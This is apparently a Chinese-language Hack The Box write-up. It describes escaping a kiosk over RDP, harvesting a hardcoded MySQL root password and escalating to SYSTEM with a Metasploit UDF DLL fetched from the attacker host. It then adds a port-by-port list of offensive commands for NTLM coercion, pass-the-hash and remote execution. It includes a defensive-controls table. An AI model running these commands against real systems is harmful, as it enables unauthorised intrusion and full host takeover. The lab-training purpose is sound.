+4. 突破 Kiosk：从图形界面拿到 cmd4.1 从 RDP 进入 kiosk用 xfreerdp 连上去（靶机关了 NLA，必须加 /sec:rdp）：
+xfreerdp3 /v:10.129.223.240 /u:KioskUser /p:&#x27;K!0sk2026#&#x27; /cert:ignore /sec:rdp
+
+连上后是一个全屏 kiosk 应用——HTB Airways 值机终端。整页只有两个可点区域：中央的 SELF CHECK-IN 圆钮，和右下角的 STAFF LOGIN。没有地址栏、没有任务栏、没有开始菜单，Alt+Tab 也切不出别的窗口。
+
+4.2 两条业务流都卡在”扫描”上kiosk 提供两条路：
+
+Self Check-in：第一步输姓名&#x2F;预订号能过，第二步要刷护照。
+Staff Login：要刷员工工牌。
+
+两条路都需要物理扫描硬件，这是设计上的”防逃逸”：不给你任何自由输入的入口。
+4.3 制造异常：关掉扫描仪两条路都卡在”扫描”这一步。这时候回到 8443 的 dashboard——那里有设备的电源开关，点一下就能把扫描仪关掉（关掉之后 Scanner 页的 Status 会从绿色 ONLINE 变成红色 OFFLINE，右上角同步显示 Scanner Offline）。
+也可以直接用 API 关：
+curl -s -X POST http://10.129.223.240:8443/api/scanner/power \  -H &#x27;Content-Type: application/json&#x27; \  -b &#x27;nxsession=988348d3155e41b895cf38d657545219&#x27; \  -d &#x27;&#123;&quot;powered&quot;:false&#125;&#x27;
+
+&#123;&quot;success&quot;:true,&quot;powered&quot;:false&#125;
+
+这就是这题的题眼。 推理链条是：
+1. 扫描仪是「可远程断电」的独立设备2. kiosk 的 SCAN BADGE 硬依赖这个设备3. 设备断电 → 操作必然失败4. 失败必然走错误处理分支5. kiosk 类应用的错误处理，几乎必然带一个「联系工作人员」超链接6. 该链接若用系统浏览器打开 → 浏览器就是逃逸出口
+
+不需要读源码就能推出来。产品设计的两难：kiosk 面向的是不会用电脑的旅客，出错时唯一合理的 UX 就是”弹框 + 告诉你去找人”，而”联系人”必然是个链接。
+4.4 弹窗 → Edge → Ctrl+O关掉扫描仪之后，回到 kiosk 点 STAFF LOGIN → SCAN BADGE。
+屏幕中央弹出一个模态错误框：
+
+注意到这个框不是应用内的 HTML 弹层，是操作系统的原生对话框——右上角有标题栏、关闭按钮，说明 kiosk 应用是通过 MessageBox&#x2F;TaskDialog 这类 Win32 API 弹的。而框里那个蓝色超链接，点下去会走 ShellExecute。
+框背后的 kiosk 界面也印证了这一点：Staff Authentication 面板上写着 Scanner offline，配一个绿色的 TRY AGAIN。扫描仪一关，整条业务流就死了——这正是我们要的。
+现在点那个超链接：
+
+页面加载失败无所谓——我们要的从来不是那个页面，是浏览器这个进程本身。 并且它是被 ShellExecute 以普通用户身份拉起来的独立进程，拥有完整的桌面权限，不受 kiosk 应用那层壳的任何限制。
+
+这就是逃逸的本质：kiosk 应用主动把”系统浏览器”这个拥有完整文件系统权限的程序借给了你。
+
+浏览器里按 Ctrl+O，弹出 Windows 原生”打开文件”对话框：
+
+这个对话框不是浏览器的一部分，是 explorer.exe&#x2F;comdlg32.dll 提供的系统组件，它具备完整的文件系统浏览能力，而且能从文件名框直接执行程序——注意它甚至没有按文件类型过滤（右侧下拉是 All files）。
+找到cmd.exe回车。
+回车之后没有直接弹出 cmd 窗口，而是 Edge 弹了一个下载提示，把 cmd.exe “下载”到了：
+C:\Users\KioskUser\Downloads\cmd.exe
+
+然后在 Downloads 面板里点 Open file 才真正跑起来。
+最终得到一个普通 cmd 窗口：
+C:\Users\KioskUser\Downloads&gt;
+
+user.txt 就在 C:\Users\KioskUser\Desktop\user.txt，直接打开即可读取。
+
+5. 权限枚举cmd 窗口拿在手上，先开个 PowerShell 干活（cmd 里敲 powershell 即可，此时身份是 kiosk-042\kioskuser）。
+5.1 先看权限，决定整条路线whoami /priv
+
+SeChangeNotifyPrivilege          Bypass traverse checking          EnabledSeUndockPrivilege                Remove computer from docking      DisabledSeIncreaseWorkingSetPrivilege    Increase a process working set    DisabledSeTimeZonePrivilege              Change the time zone              Disabled
+
+这一条输出直接砍掉了两条大路：
+
+没有 SeImpersonatePrivilege → Potato 全家桶（JuicyPotato &#x2F; RoguePotato &#x2F; PrintSpoofer &#x2F; GodPotato）全部无效。这是新手最常犯的错：看到 Windows + 低权限就想上 Potato，结果 whoami /priv 一看根本没这权限。
+没有 SeDebugPrivilege → 不能 OpenProcess 到 SYSTEM 进程，LSASS dump、procdump、MiniDumpWriteDump 这条路也断了。
+
+剩下的方向就明确了：找配置错误（可写服务、可写路径、硬编码凭据、未引号服务路径、AlwaysInstallElevated）。
+5.2 进程与端口netstat -ano | findstr LISTEN
+
+TCP  0.0.0.0:135      556TCP  0.0.0.0:445TCP  0.0.0.0:3389     3628TCP  0.0.0.0:5985TCP  0.0.0.0:8443TCP  0.0.0.0:33060    3456TCP  127.0.0.1:3306  3456    ← MySQL，只监听本地TCP  127.0.0.1:3001  5140    ← 后端 API，只监听本地
+
+两个内网服务跳出来：3306 (mysqld) 和 3001。3306 是这题的终点，3001 是 kiosk 自己的后端（HTBAirwaysKiosk 进程）。
+tasklist /svc | findstr /i &quot;mysql kiosk sysmon&quot;
+
+看到 Sysmon64.exe、WinDefend、HTBAirwaysKiosk、esbuild（说明 kiosk 是 node 打包的 Electron&#x2F;Tauri 类应用）。
+5.3 关键发现：ProgramData 里的明文密码Get-ChildItem C:\ProgramData -Recurse -Include *.bat,*.ps1,*.config,*.ini -ErrorAction SilentlyContinue
+
+在 C:\ProgramData\HTB Airways\ 下找到一个定时任务脚本 refresh-dates.bat：
+@echo offC:\MySQL\bin\mysql.exe -u root -pHTB@irw4ys_DB!2026 -e &quot;UPDATE airports SET last_sync=NOW();&quot;
+
+MySQL root 明文密码。 而且这个位置很值得记：C:\ProgramData 默认对所有认证用户可读（CREATOR OWNER + Users:(RX)），是 Windows 上最容易漏的凭据藏匿点之一。HTB 里出现的频率极高。
+
+6. MySQL UDF 提权6.1 先确认三个前提拿到 MySQL root 不等于 SYSTEM。要先验证三件事：
+sc qc MySQL80
+
+SERVICE_START_NAME : LocalSystemBINARY_PATH_NAME   : C:\MySQL\bin\mysqld.exe --defaults-file=C:\MySQL\my.ini MySQL80
+
+① mysqld 以 LocalSystem 运行——这是提权成立的地基。
+icacls C:\MySQL\lib\plugin
+
+C:\MySQL\lib\plugin NT AUTHORITY\Authenticated Users:(I)(M)                    NT AUTHORITY\SYSTEM:(I)(F)                    BUILTIN\Administrators:(I)(F)
+
+② plugin 目录对任意认证用户可写（(I)(M) &#x3D; 继承的修改权限）。这是配置错误。
+select version(), @@secure_file_priv, @@plugin_dir;
+
+8.0.42   |  NULL                        |  C:\MySQL\lib\plugin\
+
+③ 有 FILE + CREATE 权限（root 默认有）。注意 secure_file_priv = NULL 不影响 UDF——它只约束 INTO OUTFILE 和 LOAD_FILE，而 UDF 走的是 LoadLibrary，是完全不同的机制。很多人看到 secure_file_priv=NULL 就放弃，是误判。
+6.2 udf64.dll 到底是什么用的是 Metasploit 自带的那份：
+cp /usr/share/metasploit-framework/data/exploits/mysql/lib_mysqludf_sys_64.dll /tmp/www/udf64.dll
+
+7168 字节，UPX 3.91 压缩（时间戳 2017-12-06）。脱壳后 10752 字节：
+upx -d udf64.dll -o udf_unpacked.dll
+
+导出表：
+lib_mysqludf_sys_info    sys_eval    sys_get    sys_bineval      _init/_deinit        _init       _init        _init                        sys_exec    sys_set                          _init       _init
+
+导入表才是关键：
+
+
+
+DLL
+导入
+用途
+
+
+
+KERNEL32.DLL
+VirtualAlloc, CreateThread, WaitForSingleObject, TerminateProcess
+分配可执行内存并起线程 → 跑机器码
+
+
+MSVCR80.dll
+system, _popen, _pclose, getenv, fgets, strncpy
+调用 cmd、捕获输出
+
+
+LANG=C objdump -p udf_unpacked.dll | grep -A30 &quot;DLL Name: MSVCR80&quot;
+
+六个函数的分工：
+
+
+
+函数
+实现
+效果
+
+
+
+sys_eval(cmd)
+_popen(cmd,&quot;r&quot;) + fgets 循环读
+执行并回显输出
+
+
+sys_exec(cmd)
+system(cmd)
+执行，只返回退出码
+
+
+sys_bineval(hex)
+VirtualAlloc(PAGE_EXECUTE_READWRITE) → 拷 shellcode → CreateThread
+直接跑任意 shellcode
+
+
+sys_get(name)
+getenv(name)
+读环境变量
+
+
+sys_set(name,val)
+SetEnvironmentVariableA
+写环境变量
+
+
+lib_mysqludf_sys_info()
+返回版本串
+验证加载成功
+
+
+6.3 为什么这条链能到 SYSTEMmysqld.exe 以 LocalSystem 运行        ↓LoadLibrary(&quot;C:\MySQL\lib\plugin\udf64.dll&quot;)  ← 加载进 mysqld 的地址空间        ↓同一进程 = 同一访问令牌        ↓sys_eval 里调 _popen() → CreateProcess(&quot;cmd.exe /c ...&quot;)        ↓子进程默认继承父令牌 → cmd.exe 以 nt authority\system 运行
+
+漏洞不在 DLL 里，而在”高权限服务 + 可写插件目录”的组合。DLL 只是一个把”进程内代码执行”翻译成”SQL 函数调用”的转接器。
+6.4 MySQL 的 UDF 机制（为什么 CREATE FUNCTION 就能加载任意代码）CREATE FUNCTION sys_eval RETURNS STRING SONAME &#x27;udf64.dll&#x27;;
+
+这一句做了三件事：
+
+拼路径：@@plugin_dir + \ + udf64.dll → C:\MySQL\lib\plugin\udf64.dll
+加载：调用 Windows LoadLibrary() 把 DLL 映射进 mysqld 进程（Linux 上是 dlopen()）
+符号绑定：按约定找 sys_eval_init（首次调用的初始化，校验参数）、sys_eval（每次执行）、sys_eval_deinit（卸载）
+
+-- init 函数里的校验就体现为这些报错Expected exactly one string type parameterNo arguments allowed (udf: lib_mysqludf_sys_info)lib_mysqludf_sys version 0.0.4
+
+整个机制没有签名校验、没有路径白名单、不检查 DLL 内容。 这是 MySQL 的设计（UDF 的初衷是让 DBA 用 C 写高性能函数），但也意味着：谁能写 plugin_dir，谁就能在数据库进程里执行任意代码。
+6.5 操作步骤① 传 DLL 到靶机
+445 不通、WinRM 不通，只能从攻击机拉。开个 http 服务分发：
+cd /tmp/www &amp;&amp; python3 -m http.server 8000
+
+（DLL 就用 metasploit 自带那个：cp /usr/share/metasploit-framework/data/exploits/mysql/lib_mysqludf_sys_64.dll /tmp/www/udf64.dll）
+靶机侧：
+cd C:\Users\KioskUser\Downloadscurl.exe -s -o udf64.dll http://10.10.16.195:8000/udf64.dll(Get-Item udf64.dll).Length    # 7168 才说明完整
+
+两个坑：
+
+curl.exe 是唯一可靠的下载工具。 PowerShell 的 (New-Object Net.WebClient).DownloadString(...) 会报 Unable to connect to the remote server——它走 .NET 的 HTTP 栈，会尝试系统代理设置（靶机上配了 WinHTTP 代理&#x2F;自动发现），而 curl.exe 直连不走代理。同样地，Invoke-WebRequest 也经常因为这个原因连不上监听器。
+
+小文件能过、7KB 的 DLL 过不去 → 先怀疑 MTU。 OpenVPN 的 tun0 默认 MTU 1500，UDP 封装后实际可用载荷更小，大包被中间设备悄悄丢弃，表现为”连接建立、请求发出、然后卡死或 0 字节”，而且不报错（curl 会静默截断）。解决：
+sudo ip link set dev tun0 mtu 1200
+
+经验规律：小数据能过、大文件过不了 → 先查 MTU，别急着怀疑防火墙或程序 bug。 验证方法 ping -s 1400 -M do &lt;target&gt; 二分探。
+
+
+② 拷到 plugin 目录
+Copy-Item C:\Users\KioskUser\Downloads\udf64.dll C:\MySQL\lib\plugin\udf64.dll
+
+
+坑：cmd 的 copy 在这里静默失败（返回成功但文件没写进去，可能是路径权限或 AV 干预），改用 PowerShell 的 Copy-Item 才成功。遇到”复制成功但文件不存在”时换 PowerShell cmdlet 试试。
+
+③ 建函数
+mysql -u root -p&#x27;HTB@irw4ys_DB!2026&#x27;
+
+CREATE FUNCTION sys_eval RETURNS STRING SONAME &#x27;udf64.dll&#x27;;-- Query OK, 0 rows affected (0.04 sec)
+
+④ 执行
+select sys_eval(&#x27;whoami&#x27;);
+
+6.6 坑一：反斜杠被转义吞掉第一次读 root.txt 写成：
+select sys_eval(&#x27;type C:\Users\Administrator\Desktop\root.txt&#x27;);
+
+结果报”找不到文件”。原因：MySQL 字符串里 \U、\A、\D、\r、\t 都是转义序列，\U 不是合法转义会被吞成 U，于是路径变成：
+C:UsersAdministratorDesktopoot.txt
+
+而 C:Users 在 cmd 里被解释成”C: 盘的当前目录”（即 C:\MySQL\data），所以它列的根本是别的目录。
+正确写法是双反斜杠：
+select sys_eval(&#x27;type C:\\Users\\Administrator\\Desktop\\root.txt&#x27;);
+
+或者改用正斜杠（Windows 的 cmd 也认）：
+select sys_eval(&#x27;type C:/Users/Administrator/Desktop/root.txt&#x27;);
+
+6.7 坑二：结果变成 0x 十六进制串执行成功，但输出是这样的：
++---------------------------------------------------+| sys_eval(&#x27;whoami&#x27;)                                |+---------------------------------------------------+| 0x6E74205C7574686F726974795C73797374656D         |+---------------------------------------------------+
+
+不是没执行，是被转成了 hex。 实际在 mysql 客户端里长这样：
+
+两层原因：
+
+lib_mysqludf_sys 返回的是 C 的 char*，包装成 STRING_RESULT 时没有声明字符集，MySQL 把它标成 charset 63（binary），类型上就是 BLOB。
+MySQL 8.0.19 起，客户端 --binary-as-hex 默认值改成了 true——只要列类型是 binary，客户端就自动按 0x... 显示。
+
+三种解法：
+-- 法一：强制转字符（推荐，不用重连）select cast(sys_eval(&#x27;whoami&#x27;) as char(200));select convert(sys_eval(&#x27;whoami&#x27;) using utf8mb4);-- 法二：连客户端时关掉开关-- mysql -u root -p&#x27;...&#x27; --binary-as-hex=0
+
+法三（最实用）：干脆不要回显，让 SQL 帮你写文件。 反正 UDF 已经能做任意事了，直接把输出重定向到可读目录：
+select sys_exec(&#x27;cmd.exe /c whoami &gt; C:\\Users\\KioskUser\\Downloads\\out.txt 2&gt;&amp;1&#x27;);
+
+然后回到 PowerShell 会话 type out.txt，干净、不受客户端显示策略影响、也不受转义问题困扰。
+已经拿到 hex 的话，就地解码：
+echo 6E74205C7574686F726974795C73797374656D | xxd -r -p# nt authority\system
+
+或者在 MySQL 里：select unhex(&#39;6E74...&#39;);
+6.8 结果select cast(sys_eval(&#x27;whoami&#x27;) as char(100));-- nt authority\systemselect cast(sys_eval(&#x27;type C:\\Users\\Administrator\\Desktop\\root.txt&#x27;) as char(100));
+
+user.txt 与 root.txt 均拿到。
+
+7. 防御视角：每个环节该有什么控制
+
+
+环节
+应有控制
+本题现状
+
+
+
+/api/status
+需要认证；序列号不算秘密，不该当密码
+❌ 无鉴权直出
+
+
+设备密码
+独立强密码 + 出厂强制修改
+❌ 序列号直接当密码
+
+
+Dashboard 凭据展示
+不展示，或只展示用户名+改密入口
+❌ 明文展示 kiosk 密码
+
+
+kiosk 账户
+禁用 RDP；用 Assigned Access &#x2F; Shell Launcher 锁定
+❌ 可 RDP 且权限足以跑任意程序
+
+
+kiosk 错误处理
+弹窗不提供可外部打开的链接
+❌ 支持链接拉起系统 Edge
+
+
+Edge 策略
+禁用 Ctrl+O、下载、地址栏
+❌ 全开
+
+
+MySQL 服务身份
+NT SERVICE\MySQL80 虚拟账户
+❌ LocalSystem
+
+
+plugin_dir ACL
+仅 Administrators + SERVICE 可写
+❌ Authenticated Users:(I)(M)
+
+
+凭据管理
+不硬编码；用 Windows 凭据管理器或托管身份
+❌ .bat 明文
+
+
+运行时检测
+Sysmon：mysqld 加载非签名 DLL、mysqld 起 cmd.exe
+⚠️ Sysmon 在跑，无告警
+
+
+三个最值得单独强调的点：
+
+secure_file_priv = NULL 给人虚假的安全感。 它只约束 INTO OUTFILE&#x2F;LOAD_FILE，UDF 走 LoadLibrary，是完全独立的通道。要防 UDF，唯一的办法是把 plugin_dir 设成不可写的受保护目录（并配合 plugin_dir 只读挂载）。
+
+kiosk 逃逸的根因不是”浏览器能开”，而是”错误处理把系统资源交出去了”。 只要应用在受限会话里调用 shell.openExternal、ShellExecute、Process.Start 去打开浏览器&#x2F;文件夹&#x2F;帮助文档，就等于把整个桌面还给了用户。正确的做法是错误页在应用内渲染，或者用受限的 msedge --kiosk 且组策略锁死文件对话框。
+
+nxc 的 [-] 不等于密码错。 判读协议层错误（SSL_NOT_ALLOWED_BY_SERVER、ACCESS_DENIED、STATUS_LOGON_FAILURE）能省下大量瞎猜时间。
+
+
+
+附：坑位速查表
+
+
+#
+现象
+原因
+解法
+
+
+
+1
+curl https://ip:8443 报 wrong version number
+8443 是明文 HTTP
+改用 http://
+
+
+2
+xfreerdp 报 SSL_NOT_ALLOWED_BY_SERVER
+靶机关了 NLA
+加 /sec:rdp
+
+
+3
+DownloadString 报 Unable to connect
+.NET 走系统代理
+改 curl.exe &#x2F; certutil
+
+
+4
+小文件能传、7KB DLL 传不过去
+tun0 MTU 1500 导致大包被丢
+ip link set tun0 mtu 1200
+
+
+5
+copy 返回成功但文件不存在
+cmd copy 在此环境失效
+改 Copy-Item
+
+
+6
+sys_eval 里路径少了反斜杠
+MySQL 把 \U 等当转义
+写 \\
+
+
+7
+查询结果变成 0x6E74...
+UDF 返回 binary + 客户端 --binary-as-hex
+cast(... as char) 或 sys_exec 重定向到文件
+
+
+8
+impacket-wmiexec 无输出卡死
+445 被 filtered
+走 RDP，别浪费时间
+
+
+9
+nxc winrm 返回 [-]
+账户不在 Remote Management Users 组
+不等于密码错，改试 RDP
+
+
+10
+dir /s /b 后终端卡住
+node_modules 几十万行输出淹没缓冲区
+加 findstr 过滤或限定目录
+
+
+
+附：方法论总结这题的价值在于它把三类完全不同的缺陷串成了一条链：
+
+认证设计缺陷（serial-as-password）—— 属于”设计级”，扫描器扫不出来
+受限环境逃逸（kiosk 错误处理 → 系统浏览器）—— 属于”架构级”，需要理解产品逻辑
+系统配置错误（LocalSystem + 可写 plugin_dir + 硬编码密码）—— 属于”运维级”，靠枚举发现
+
+打这类题的实战心法：
+
+先看 whoami /priv 再选提权路线。 没有 SeImpersonate 就别碰 Potato，没有 SeDebug 就别想 dump LSASS。
+C:\ProgramData、C:\Users\Public、服务 binary 目录 是 Windows 上找硬编码凭据的三个必查点。
+端口 filtered 和 closed 的区别决定了攻击面。 445 filtered 直接砍掉半个 impacket 工具箱。
+受限环境里，”让正常流程失败”比”找漏洞”更有效。 错误处理路径的权限检查往往比正常路径松。
+能一步到位就不要搭脚手架。 弹一个系统原生对话框、借一个现成浏览器，比写 payload、开监听、打通回连都快得多——kiosk 这类目标，最短路径永远在它的错误处理里。
+
+
+附：端口逐个拆解——每个端口正常该怎么打前面写的是「这题的路」。这一节换个视角：把每个开放端口当成独立靶标，看正常情况下该对它做什么。真实环境里你不知道哪条路通，所以每个端口都得有一套标准动作，靠反应速度和判断顺序取胜，而不是靠碰运气。
+先看总表，后面逐个展开。
+
+
+
+端口
+服务
+本题状态
+正常情况下值不值得投入
+
+
+
+135&#x2F;tcp
+MSRPC Endpoint Mapper
+open
+中——看能否匿名枚举、能否被强制认证
+
+
+139&#x2F;tcp
+NetBIOS Session
+filtered
+低——但要看是 filtered 还是 closed
+
+
+445&#x2F;tcp
+SMB
+filtered
+低——它一挂，半个 impacket 工具箱就废了
+
+
+3389&#x2F;tcp
+RDP
+open
+高——唯一能拿到桌面的入口
+
+
+5985&#x2F;tcp
+WinRM
+open
+高——只要凭据对，一击必杀
+
+
+8443&#x2F;tcp
+HTTP (HTTPAPI)
+open
+最高——本题入口
+
+
+3306&#x2F;tcp
+MySQL
+仅 127.0.0.1
+拿到 shell 后的提权跳板
+
+
+33060&#x2F;tcp
+MySQL X Protocol
+open
+中——常被忽略的旁路
+
+
+47001&#x2F;tcp
+WinRM over HTTPAPI
+open
+低——5985 的影子
+
+
+49664-49669
+RPC 动态端口
+open
+低——跟着 135 走
+
+
+135&#x2F;tcp — MSRPCEndpoint Mapper。它本身不提供业务功能，但它是所有 RPC 服务的目录服务：任何 RPC 客户端先连 135 问「某某接口在哪个端口」，然后才去连那个动态端口（本题的 49664-49669 就是这么来的）。
+正常情况下要做四件事：
+① 看能不能匿名枚举。 老系统上 rpcclient 空会话能直接吐出用户、组、共享：
+rpcclient -U &#x27;&#x27; -N 10.129.223.240rpcclient $&gt; enumdomusersrpcclient $&gt; enumdomgroupsrpcclient $&gt; querydominfo
+
+现代 Windows（Server 2016 以后）默认禁止匿名枚举，返回 NT_STATUS_ACCESS_DENIED 是正常的，不用纠结。也可以直接上：
+enum4linux-ng -A 10.129.223.240nxc smb 10.129.223.240 -u &#x27;&#x27; -p &#x27;&#x27; --shares
+
+② 枚举接口列表。 知道装了哪些 RPC 服务，就知道这台机器跑什么业务组件：
+impacket-rpcdump 10.129.223.240 | tee rpc_endpoints.txt
+
+输出里认几个关键 UUID：12345778-1234-abcd-... 是 LSARPC，e1af8308-5d1f-11c9-91a4-08002b14a0fa 是 EPM 自己，c681d488-... 是 DRS（域控才有），12345678-1234-abcd-ef00-0123456789ab 是 spoolss（打印服务，这个出现就说明 PrinterBug 有戏）。
+③ 判断能不能被强制认证（coerce）。 这是 135 最有价值的用法。只要目标上有打印服务或 EFSNRPC，就能让它主动来连你的机器，从而窃取 NetNTLMv2 哈希去离线爆破，或者配合 AD CS 打 relay：
+# 先起监听responder -I tun0 -v# PrinterBugpython3 printerbug.py &#x27;KIOSK-042/KioskUser:K!0sk2026#@10.129.223.240&#x27; 10.10.16.195# PetitPotampython3 PetitPotam.py -u KioskUser -p &#x27;K!0sk2026#&#x27; -d KIOSK-042 10.10.16.195 10.129.223.240
+
+本题没走这条：KioskUser 是本地账户，且 135 上暴露的接口里没有可直接调用的 spoolss&#x2F;EFSRPC 触发点，回连地址也没法从 kiosk 那一侧解析。但在域环境里，这条路的成功率极高——域内任何一台机器的任意一个域账户，往往就足够打穿。
+④ DCOM 横向。 135 开着意味着 DCOM 可协商，理论上能用 impacket-dcomexec 起 shell。但它默认依赖 445 回连（SMB 取输出），本题 445 filtered，所以不值得试：
+impacket-dcomexec &#x27;KIOSK-042/KioskUser:K!0sk2026#@10.129.223.240&#x27; &#x27;whoami&#x27;# → 卡住直到超时，因为要连 445
+
+
+判断要点：135 开着但 445 挂了，等于「有目录没货架」。别在 DCOM&#x2F;wmiexec 上耗时间，转 RDP 或 WinRM。
+
+139&#x2F;445&#x2F;tcp — SMB（本题被 filter）这两个端口是 Windows 渗透的主战场，nmap 报 filtered 而不是 closed，说明是防火墙 DROP 而不是没有服务——差别很大：
+
+closed：主机回了 RST，服务真没开。
+filtered：包被丢弃，没有任何回应（或 ICMP 禁止）。服务很可能开着，只是不给你连。
+
+确认手段：
+nmap -p139,445 -Pn --reason 10.129.223.240# 看 REASON 列：no-response 是 DROP，reset 是 closednc -zv -w3 10.129.223.240 445
+
+如果确实是 filtered，先问一句「是不是只对某些源开放」：换源端口、换源 IP（如果有第二块网卡&#x2F;跳板）、试 IPv6，都值得试一次。但从外网入口进来基本没戏。
+若 445 是通的，标准动作是一整套（本题用不上，但必须会）：
+# 版本与安全配置nmap -p445 --script smb-os-discovery,smb-security-mode,smb2-security-mode,smb-vuln-* 10.129.223.240# 共享枚举（有凭据 / 空会话）nxc smb 10.129.223.240 -u KioskUser -p &#x27;K!0sk2026#&#x27; --shares --users --groups --loggedon-userssmbclient -L //10.129.223.240 -U &#x27;KIOSK-042/KioskUser%K!0sk2026#&#x27;smbmap -H 10.129.223.240 -u KioskUser -p &#x27;K!0sk2026#&#x27; -R# 远程执行三件套impacket-wmiexec &#x27;KIOSK-042/KioskUser:K!0sk2026#@10.129.223.240&#x27; &#x27;whoami&#x27;impacket-psexec &#x27;KIOSK-042/Administrator:pass@10.129.223.240&#x27;impacket-smbexec &#x27;KIOSK-042/Administrator:pass@10.129.223.240&#x27;# 哈希传递（不需要明文）impacket-wmiexec -hashes :&lt;NTLM&gt; &#x27;KIOSK-042/Administrator@10.129.223.240&#x27;
+
+记住这条链：445 通 + 本地管理员哈希 = 直接 SYSTEM。这也是为什么 445 一关，整题的难度会陡增一个档次。
+3389&#x2F;tcp — RDP本题唯一的落脚点。RDP 的价值不在于漏洞，而在于它能给你一个完整的桌面——图形界面里可以点、可以开程序、可以看剪贴板，对一个被锁死的 kiosk 应用来说，桌面就是最大的突破口。
+① 先探协议层，别急着连。 RDP 的失败原因特别多，一个个读：
+nxc rdp 10.129.223.240 -u KioskUser -p &#x27;K!0sk2026#&#x27;# → SSL_NOT_ALLOWED_BY_SERVER：NLA 关闭，客户端必须走裸 RDP# → STATUS_LOGON_FAILURE：密码错# → ACCOUNT_DISABLED / ACCOUNT_LOCKED_OUT：账户状态问题# → STATUS_ACCOUNT_RESTRICTION：登录时段/工作站限制nmap -p3389 --script rdp-enum-encryption,rdp-ntlm-info 10.129.223.240
+
+rdp-ntlm-info 能直接吐出 NetBIOS 域名、DNS 名、操作系统版本，在没凭据的时候这就是免费的指纹识别。
+② 连。 不同客户端对 NLA 的默认行为不一样，/sec:rdp 是本题的钥匙：
+# Linux（本机用 xfreerdp3 或 xfreerdp）xfreerdp3 /v:10.129.223.240 /u:KioskUser /p:&#x27;K!0sk2026#&#x27; /cert:ignore /sec:rdpxfreerdp3 /v:10.129.223.240 /u:KioskUser /p:&#x27;K!0sk2026#&#x27; /cert:ignore /sec:rdp /dynamic-resolution +clipboard# 有哈希没明文（需要目标允许 Restricted Admin 模式）xfreerdp3 /v:10.129.223.240 /u:Administrator /pth:&lt;NTLM&gt; /cert:ignore /sec:rdp# Windows 自带mstsc /v:10.129.223.240
+
+
+/pth: 能不能用，取决于目标是否开了 DisableRestrictedAdmin=0。默认是关的，所以哈希传 RDP 这条在真实环境里成功率一般。
+
+③ 登录之后的标准化动作。 别一进去就瞎点，按顺序：
+whoami /all          :: 身份 + 组 + 权限，一眼定路线hostname &amp; systeminfo | findstr /B /C:&quot;OS Name&quot; /C:&quot;OS Version&quot;net user             :: 本地账户列表net localgroup Administratorsquery session        :: 有几个会话，有没有别人的
+
+如果发现自己已经在一个受限会话里（kiosk、Assigned Access、Shell Launcher），那就别想着「开个 cmd」——先看这个壳是怎么限制你的：任务管理器能不能调出来、Ctrl+Shift+Esc 有没有被拦、应用内有没有能拉起外部程序的入口。本题的所有思路都是从这一步推出来的。
+④ RDP 的其他用途（知道就好，本题不涉及）：会话劫持 tscon &lt;id&gt; /dest:rdp-tcp#0（要 SYSTEM）、RDP 中间人（需证书）、BlueKeep CVE-2019-0708（仅 Win7&#x2F;2008）。现代 Windows 上 RDP 本身极少有可直接利用的 RCE。
+5985&#x2F;tcp — WinRMWindows 远程管理，本质是 SOAP over HTTP。它是权限验证最快、最干净的入口——只要有凭据且账户在 Remote Management Users 组里，一条命令就是 SYSTEM 级 shell。
+# 认证测试nxc winrm 10.129.223.240 -u KioskUser -p &#x27;K!0sk2026#&#x27;nxc winrm 10.129.223.240 -u KioskUser -H &lt;NTLM&gt;      # 哈希# 交互式 shellevil-winrm -i 10.129.223.240 -u KioskUser -p &#x27;K!0sk2026#&#x27;evil-winrm -i 10.129.223.240 -u Administrator -H &lt;NTLM&gt;# 单条命令impacket-wmiexec 也可，但 WinRM 更稳：nxc winrm 10.129.223.240 -u Administrator -p &#x27;pass&#x27; -x &#x27;whoami&#x27;
+
+本题的坑值得单独记：nxc winrm 返回 [-] 时，第一反应是「密码错了」——错。[-] 只表示这次认证没通过，原因可能是：
+
+密码错（STATUS_LOGON_FAILURE）
+账户不在 Remote Management Users &#x2F; Administrators 组（本题就是这条，服务端直接拒绝，不告诉你原因）
+WinRM 服务没配 AllowUnencrypted、或者只监听 HTTPS
+
+所以看到 [-] 之后，一定要换一个协议验证同一组凭据（RDP、SMB、LDAP），确认密码本身对不对。本题就是靠 RDP 证明了凭据有效。
+
+另外：5986 是 WinRM over HTTPS，如果只开 5986 不开 5985，evil-winrm 要加 -S。
+
+8443&#x2F;tcp — HTTP（本题入口）nmap 把它标成 http 而不是 https-alt，这个细节就是本题的第一个突破口：8443 上跑的是明文 HTTP。
+curl -s -i http://10.129.223.240:8443/ | head -20# Server: Microsoft-HTTPAPI/2.0
+
+Microsoft-HTTPAPI/2.0 这个 banner 很有信息量：它不是 IIS（IIS 会写 Microsoft-IIS/10.0），而是 .NET HttpListener 或者某个自研 Windows 服务通过 http.sys 注册的端点。这意味着：多半是个 C# 写的小服务、路由和鉴权都是手搓的、默认没有 IIS 那套安全基线。
+对这种自研 HTTP 服务，标准流程是：
+① 抓全部响应头，看安全配置。
+curl -s -D- -o /dev/null http://10.129.223.240:8443/
+
+本题直接吐出了 Access-Control-Allow-Origin: * 和 Access-Control-Allow-Methods: GET POST PUT OPTIONS——CORS 全开。单看这一条不算漏洞，但它说明开发者对安全头基本没概念，后面大概率还有更严重的。
+② 目录&#x2F;路径爆破。 自研服务的路径往往很语义化（/api/...、/admin、/status）：
+ffuf -u http://10.129.223.240:8443/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -mc 200,204,301,302,401,403 -fs 0dirsearch -u http://10.129.223.240:8443 -e aspx,ashx,asmx,json,config
+
+本题 /api/status 是未鉴权的，直接吐了设备序列号——这就是整条链的起点。
+③ 看 JS &#x2F; 前端资源。 自研服务的接口名经常硬编码在页面脚本里，比盲猜快十倍：
+curl -s http://10.129.223.240:8443/login | grep -oE &#x27;(src|href)=&quot;[^&quot;]+&quot;&#x27;curl -s http://10.129.223.240:8443/js/app.js | grep -oiE &#x27;&quot;/?api/[a-z/]+&quot;&#x27;
+
+④ 试默认凭据、试「不是密码的密码」。 本题的序列号（NX-DH-2024-B7042）本身就该被当成候选密码。这个思路在 IoT &#x2F; 设备管理面板上几乎百发百中——设备出厂时往往就用序列号、MAC、型号当默认密码。任何能从 banner、错误页、API 返回值里拿到的设备标识，都该往密码框里塞一次。
+⑤ 逐个接口测鉴权。 拿到一个未鉴权接口后，把同目录下的兄弟接口按「读→写→执行」的顺序全试一遍：
